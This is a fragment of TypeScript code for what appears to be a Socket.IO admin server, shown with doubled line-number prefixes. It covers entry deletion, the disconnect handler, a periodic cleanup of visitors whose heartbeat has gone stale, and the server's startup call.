+   642→   642→    if (idx !== -1) {
+   643→   643→      entries.splice(idx, 1);
+   644→   644→      saveEntries();
+   645→   645→      io.emit('entry-deleted', { sessionId: data.sessionId });
+   646→   646→      console.log(`[Admin WS] Entry deleted: ${data.sessionId}`);
+   647→   647→    }
+   648→   648→  });
+   649→   649→
+   650→   650→  socket.on('disconnect', (reason) => {
+   651→   651→    for (const [sessionId, socketId] of sessions.entries()) {
+   652→   652→      if (socketId === socket.id) { sessions.delete(sessionId); break; }
+   653→   653→    }
+   654→   654→    console.log(`[Admin WS] Client disconnected: ${socket.id} (${reason})`);
+   655→   655→  });
+   656→   656→});
+   657→   657→
+   658→   658→/* ============================================================
+   659→   659→   Cleanup stale visitors every 10 seconds.
+   660→   660→   A visitor is considered stale if no heartbeat has been received
+   661→   661→   in the last 30 seconds (VISITOR_TIMEOUT_MS).
+   662→   662→   ============================================================ */
+   663→   663→setInterval(() => {
+   664→   664→  const now = Date.now();
+   665→   665→  const stale: string[] = [];
+   666→   666→  for (const [sessionId, visitor] of liveVisitors.entries()) {
+   667→   667→    if (now - visitor.lastSeen > VISITOR_TIMEOUT_MS) {
+   668→   668→      stale.push(sessionId);
+   669→   669→    }
+   670→   670→  }
+   671→   671→  for (const sessionId of stale) {
+   672→   672→    liveVisitors.delete(sessionId);
+   673→   673→    io.emit('visitor-leave', { sessionId });
+   674→   674→    console.log(`[Admin WS] Visitor timed out: ${sessionId.substring(0, 8)} (${liveVisitors.size} live)`);
+   675→   675→  }
+   676→   676→}, CLEANUP_INTERVAL_MS);
+   677→   677→
+   678→   678→httpServer.listen(PORT, () => console.log(`[Admin WS] Server on port ${PORT}, ${entries.length} entries, ${liveVisitors.size} live visitors`));
+   679→   679→
